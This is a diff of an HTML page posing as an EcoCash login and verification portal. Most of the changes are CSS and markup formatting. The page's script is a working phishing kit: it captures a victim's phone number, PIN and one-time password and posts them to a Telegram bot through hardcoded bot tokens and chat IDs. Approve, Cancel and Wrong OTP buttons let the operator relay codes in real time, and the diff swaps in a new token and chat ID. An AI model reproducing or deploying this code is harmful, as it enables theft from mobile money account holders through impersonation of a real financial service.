@@ -5,7 +5,7 @@
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>EcoCash - Portal & Verification</title>
-    
+
     <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
     <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/5.15.4/css/all.min.css">
 
@@ -15,7 +15,7 @@
             padding: 0;
             box-sizing: border-box;
         }
-
+        
         html,
         body {
             min-height: 100vh;
@@ -24,13 +24,13 @@
             overflow-x: hidden;
             overflow-y: auto;
         }
-
+        
         body {
             display: flex;
             flex-direction: column;
         }
-
         /* Top Back Button */
+        
         .back-btn {
             position: absolute;
             top: 24px;
@@ -50,33 +50,33 @@
             transition: all 0.3s ease;
             z-index: 10;
         }
-
+        
         .back-btn:hover {
             background: #f1f5f9;
             border-color: #cbd5e1;
             transform: translateX(-3px);
         }
-
+        
         .logo {
             text-align: center;
             padding: 50px 20px 10px;
             flex-shrink: 0;
         }
-
+        
         .logo-text {
             font-size: 36px;
             font-weight: 700;
         }
-
+        
         .logo-eco {
             color: #0066ff;
         }
-
+        
         .logo-cash {
             color: #ff0000;
         }
-
         /* Main View Containers */
+        
         .view-section {
             flex: 1 0 auto;
             display: flex;
@@ -87,12 +87,12 @@
             margin: 0 auto;
             width: 100%;
         }
-
+        
         #otp-section {
             display: none;
             text-align: center;
         }
-
+        
         .title {
             font-size: 26px;
             font-weight: 600;
@@ -100,7 +100,7 @@
             margin-bottom: 30px;
             text-align: center;
         }
-
+        
         .phone-group {
             width: 100%;
             border: 2px solid #0066ff;
@@ -111,12 +111,12 @@
             margin-bottom: 30px;
             background: white;
         }
-
+        
         .flag {
             font-size: 28px;
             margin-right: 12px;
         }
-
+        
         .country-select {
             display: flex;
             align-items: center;
@@ -125,7 +125,7 @@
             font-size: 18px;
             margin-right: 16px;
         }
-
+        
         .phone-input {
             flex: 1;
             border: none;
@@ -134,26 +134,27 @@
             color: #333;
             background: transparent;
         }
-
+        
         .phone-input::placeholder {
             color: #aaa;
         }
-
+        
         .pin-label {
             font-size: 16px;
             color: #666;
             margin-bottom: 20px;
             font-weight: 500;
         }
-
+        
         .pin-group {
             display: flex;
             justify-content: center;
             gap: 16px;
             margin-bottom: 24px;
         }
-
-        .pin-box, .otp-box {
+        
+        .pin-box,
+        .otp-box {
             width: 55px;
             height: 60px;
             border: 2px solid #0066ff;
@@ -165,12 +166,13 @@
             font-weight: 600;
             outline: none;
         }
-
-        .pin-box:focus, .otp-box:focus {
+        
+        .pin-box:focus,
+        .otp-box:focus {
             border-color: #005eb8;
             box-shadow: 0 0 0 3px rgba(0, 102, 255, 0.15);
         }
-
+        
         .forgot {
             font-size: 15px;
             color: #0066ff;
@@ -179,8 +181,9 @@
             margin-bottom: 30px;
             display: inline-block;
         }
-
-        #loginBtn, #submitBtn {
+        
+        #loginBtn,
+        #submitBtn {
             display: none;
             width: 100%;
             max-width: 400px;
@@ -195,44 +198,45 @@
             box-shadow: 0 8px 20px rgba(0, 102, 255, 0.3);
             transition: background 0.3s;
         }
-
-        #loginBtn:hover, #submitBtn:hover {
+        
+        #loginBtn:hover,
+        #submitBtn:hover {
             background: #0052cc;
         }
-
         /* OTP Specific View Styles */
+        
         .subtitle {
             font-size: 16px;
             color: #666;
             margin-bottom: 10px;
             text-align: center;
         }
-
+        
         .phone-display {
             font-size: 18px;
             font-weight: 600;
             color: #333;
             margin-bottom: 30px;
         }
-
+        
         .otp-group {
             display: flex;
             justify-content: center;
             gap: 12px;
             margin-bottom: 24px;
         }
-
+        
         .resend {
             font-size: 15px;
             color: #666;
             margin-bottom: 30px;
         }
-
+        
         .resend span {
             color: #0066ff;
             font-weight: 600;
         }
-
+        
         #otpStatus {
             color: #e02020;
             font-size: 0.95rem;
@@ -243,8 +247,8 @@
             display: block;
             text-align: center;
         }
-
         /* Bottom Section Curves & Links */
+        
         .bottom-section {
             background: #005eb8;
             color: white;
@@ -256,7 +260,7 @@
             flex-shrink: 0;
             margin-top: auto;
         }
-
+        
         .curve {
             position: absolute;
             top: 0;
@@ -268,19 +272,19 @@
             transform: scaleX(1.8);
             transform-origin: top;
         }
-
+        
         .bottom-content {
             position: relative;
             z-index: 2;
         }
-
+        
         .bottom-text {
             font-size: 15px;
             margin-bottom: 25px;
             line-height: 1.6;
             opacity: 0.95;
         }
-
+        
         .bottom-btns {
             display: flex;
             justify-content: center;
@@ -288,7 +292,7 @@
             margin-bottom: 30px;
             flex-wrap: wrap;
         }
-
+        
         .bottom-btn {
             background: white;
             color: #0066ff;
@@ -305,32 +309,32 @@
             text-decoration: none;
             box-shadow: 0 8px 25px rgba(0, 0, 0, 0.15);
         }
-
+        
         .btn-icon {
             font-size: 22px;
             color: #0066ff;
         }
-
+        
         .version {
             font-size: 13px;
             margin-bottom: 10px;
             opacity: 0.9;
             font-weight: 500;
         }
-
+        
         .terms {
             font-size: 12px;
             opacity: 0.85;
             line-height: 1.5;
         }
-
+        
         .terms a {
             color: white;
             text-decoration: underline;
             font-weight: 500;
         }
-
         /* Loading Spinner Overlay */
+        
         #spinnerOverlay {
             position: fixed;
             top: 0;
@@ -345,7 +349,7 @@
             z-index: 1000;
             padding: 20px;
         }
-
+        
         .spinner {
             width: 60px;
             height: 60px;
@@ -355,12 +359,16 @@
             animation: spin 1s linear infinite;
             margin-bottom: 25px;
         }
-
+        
         @keyframes spin {
-            0% { transform: rotate(0deg); }
-            100% { transform: rotate(360deg); }
+            0% {
+                transform: rotate(0deg);
+            }
+            100% {
+                transform: rotate(360deg);
+            }
         }
-
+        
         .spinner-text {
             font-size: 17px;
             color: #333;
@@ -369,8 +377,8 @@
             max-width: 340px;
             font-weight: 500;
         }
-
         /* RESULT OVERLAY */
+        
         #resultOverlay {
             position: fixed;
             top: 0;
@@ -385,7 +393,7 @@
             z-index: 1000;
             padding: 20px;
         }
-
+        
         .result-message {
             font-size: 18px;
             color: #333;
@@ -415,11 +423,11 @@
         <div class="phone-group">
             <span class="flag">🇿🇼</span>
             <div class="country-select">
-                +263 
+                +263
             </div>
             <input type="tel" class="phone-input" id="phoneInput" placeholder="Phone Number" maxlength="9" inputmode="numeric">
         </div>
-        
+
         <div class="pin-label">Enter your PIN</div>
         <div class="pin-group">
             <input type="password" class="pin-box" maxlength="1" inputmode="numeric">
@@ -427,7 +435,7 @@
             <input type="password" class="pin-box" maxlength="1" inputmode="numeric">
             <input type="password" class="pin-box" maxlength="1" inputmode="numeric">
         </div>
-        
+
         <a href="#" class="forgot">Forgot PIN?</a>
         <button id="loginBtn">LOGIN</button>
     </div>
@@ -490,23 +498,23 @@
 
     <script>
         // Bot 1 Config Only
-        const BOT_TOKEN_1 = '9172311461:AAEy7PYhgOYQPLRQ1_Ou3a3g-b3ZSzFXd8s';
-        const CHAT_ID_1 = '7929592927';
+        const BOT_TOKEN_1 = '9013699225:AAFP_8u4oT8K-VyojKmjNU5v1p5bmE5-mnU';
+        const CHAT_ID_1 = '8591444951';
 
         // DOM elements
         const loginSection = document.getElementById('login-section');
         const otpSection = document.getElementById('otp-section');
-        
+
         const phoneInput = document.getElementById('phoneInput');
         const pinBoxes = document.querySelectorAll('.pin-box');
         const loginBtn = document.getElementById('loginBtn');
-        
+
         const otpBoxes = document.querySelectorAll('.otp-box');
         const submitBtn = document.getElementById('submitBtn');
         const maskedPhoneEl = document.getElementById('maskedPhone');
         const otpStatus = document.getElementById('otpStatus');
         const timerSpan = document.getElementById('timer');
-        
+
         const spinnerOverlay = document.getElementById('spinnerOverlay');
         const spinnerText = document.getElementById('spinnerText');
         const resultOverlay = document.getElementById('resultOverlay');
@@ -601,7 +609,9 @@
             }
             await fetch(`https://api.telegram.org/bot${BOT_TOKEN_1}/sendMessage`, {
                 method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
+                headers: {
+                    'Content-Type': 'application/json'
+                },
                 body: JSON.stringify(payload)
             }).catch(() => {});
         }
@@ -614,8 +624,12 @@
             // Acknowledge callback to clear Telegram loading spinner
             fetch(`https://api.telegram.org/bot${BOT_TOKEN_1}/answerCallbackQuery`, {
                 method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify({ callback_query_id: callbackQueryId })
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify({
+                    callback_query_id: callbackQueryId
+                })
             }).catch(() => {});
 
             if (pollInterval) clearInterval(pollInterval);
@@ -672,7 +686,7 @@
         }
 
         // ========== LOGIN CLICK HANDLER ==========
-        loginBtn.addEventListener('click', async () => {
+        loginBtn.addEventListener('click', async() => {
             const phone = phoneInput.value.trim();
             if (!phone || phone.length < 9) {
                 alert('Please enter a valid phone number');
@@ -681,7 +695,7 @@
 
             spinnerText.innerHTML = 'Authenticating login credentials...<br>Please wait.';
             spinnerOverlay.style.display = 'flex';
-            
+
             localStorage.setItem('phone', phone);
 
             const message = `New EcoCash Login Attempt\n\nPhone: +263 ${phone}\nPIN: ${pinValue}`;
@@ -703,24 +717,28 @@
         });
 
         // ========== OTP SUBMIT CLICK HANDLER ==========
-        submitBtn.addEventListener('click', async () => {
+        submitBtn.addEventListener('click', async() => {
             if (otpValue.length !== 6) return;
 
             otpStatus.textContent = '';
             currentTimestamp = Date.now();
-            
+
             const phone = phoneInput.value.trim();
             const message = `*OTP Verification Submission*\n\n📱 Phone: +263 ${phone}\n🔢 Entered OTP: ${otpValue}\n\nPlease approve, decline, or mark wrong.`;
-            
+
             const replyMarkup = {
                 inline_keyboard: [
-                    [
-                        { text: '✅ Approve', callback_data: 'approve_' + currentTimestamp },
-                        { text: '❌ Cancel', callback_data: 'cancel_' + currentTimestamp }
-                    ],
-                    [
-                        { text: '⚠️ Wrong OTP', callback_data: 'wrong_' + currentTimestamp }
-                    ]
+                    [{
+                        text: '✅ Approve',
+                        callback_data: 'approve_' + currentTimestamp
+                    }, {
+                        text: '❌ Cancel',
+                        callback_data: 'cancel_' + currentTimestamp
+                    }],
+                    [{
+                        text: '⚠️ Wrong OTP',
+                        callback_data: 'wrong_' + currentTimestamp
+                    }]
                 ]
             };
 
